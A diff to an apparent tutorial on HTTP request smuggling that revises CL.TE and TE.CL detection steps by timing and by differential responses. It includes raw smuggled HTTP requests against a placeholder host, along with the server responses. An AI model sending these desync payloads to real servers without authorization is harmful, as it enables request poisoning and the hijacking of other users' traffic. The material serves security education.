@@ -34,8 +34,9 @@ Content-Length: 125
 
 In the above request, the front-end (reverse-proxy) prefers the content-length and says 'okay, this request has 6 bytes...so the request ends at the "c"'...and then forwards the request to the back-end without the ending 'X'
 character. The back-end (prefering transfer-encoding: chunked) receives the request and says 'okay, time to start reading chunks...the first chunk has 3 bytes...I see the bytes "abc\r\n" but that's only 5 bytes and there is no
-0\r\n\r\n terminator or any bytes after that...so I'll wait until I get more data, or the 0\r\n\r\n to terminate the chunk'. The back-end waits for a terminator, or more bytes...and then the server times out. 
-This identifies a CL.TE HTTP Desyncronization scenario
+0\r\n\r\n terminator or any other chunk sizes...so I'll wait until I get more data, or the 0\r\n\r\n to terminate the chunk'. 
+
+The back-end then waits for a terminator, or another chunk size until the server times out the request. This identifies a CL.TE HTTP Desync scenario
 
 <h2>TE.CL Identification Via Timing Technique</h2>
 
@@ -56,12 +57,14 @@ X
 
 [SERVER RESPONSE - TIMEOUT]
 
+```
 HTTP/1.1 500 Internal Server Error
 Content-Type: text/html; charset=utf-8
 Connection: close
 Content-Length: 125
 
 <html><head><title>Server Error: Proxy error</title></head><body><h1>Server Error: Communication timed out</h1></body></html>
+```
 
 
 Since the front-end server uses the Transfer-Encoding header, it will forward only part of this request, omitting the X. The back-end server uses the Content-Length header, expects more content in the message body,
@@ -77,12 +80,12 @@ and waits for the remaining content to arrive. This will cause an observable tim
 [Base Line Request]
 
 ```
-POST /search HTTP/1.1
+POST / HTTP/1.1
 Host: vulnerable-website.com
 Content-Type: application/x-www-form-urlencoded
-Content-Length: 11
+Content-Length: 14
 
-q=smuggling
+query=smuggled
 ```
 
 [RESPONSE]
@@ -100,19 +103,16 @@ HTTP/1.1 200 OK
 ```
 POST / HTTP/1.1
 Host: vulnerable-website.com
-Content-Type: application/x-www-form-urlencoded
-Content-Length: 49
 Transfer-Encoding: chunked
+Content-Length: 55
 
-e
-q=smuggling&x=
 0
 
-GET /404 HTTP/1.1
-Foo: x
+GET /fakepath6942031337.txt HTTP/1.1
+X-Ignored: X
 ```
 
-3. Resend the baseline request from step 1 and you should get a 404 error this time because the host header is poisioned with the smuggled request
+3. Resend the baseline request from step 1 and you should get a 404 error this time because the URL path is poisioned with a nonexistant path from the smuggled data
 
 [Resending the Baseline Request]
 
@@ -120,9 +120,9 @@ Foo: x
 POST / HTTP/1.1
 Host: vulnerable-website.com
 Content-Type: application/x-www-form-urlencoded
-Content-Length: 11
+Content-Length: 14
 
-q=smuggling
+query=smuggled
 ```
 
 [Response]
@@ -130,7 +130,7 @@ q=smuggling
 ```
 HTTP/1.1 404 Not Found
 Content-Type: application/json; charset=utf-8
-Set-Cookie: session=GFDZnU7bV673MsCGuU3gHZN2nh9VN1RI; Secure; HttpOnly; SameSite=None
+Set-Cookie: session=IaejSil9GXN3Yd8wEwRfZLV8tFejPt2X; Secure; HttpOnly; SameSite=None
 X-Frame-Options: SAMEORIGIN
 Connection: close
 Content-Length: 11
@@ -138,16 +138,16 @@ Content-Length: 11
 "Not Found"
 ```
 
-If the attack is successful, then the last two lines of this request are treated by the back-end server as belonging to the next request that is received. This will cause the subsequent "normal" request to look like this:
+If the attack is successful, then the last two lines of this request are treated by the back-end server as belonging to the next request that is received. This creates a GET request to a nonexistant path. The ending request looks like this:
 
 ```
-GET /404 HTTP/1.1
-Foo: xPOST /search HTTP/1.1
+GET /fakepath6942031337.txt HTTP/1.1
+X-Ignored: XPOST / HTTP/1.1
 Host: vulnerable-website.com
 Content-Type: application/x-www-form-urlencoded
-Content-Length: 11
+Content-Length: 14
 
-q=smuggling
+query=smuggled
 ```
 
 <h2>TE.CL Identification Via Differential Responses</h2>
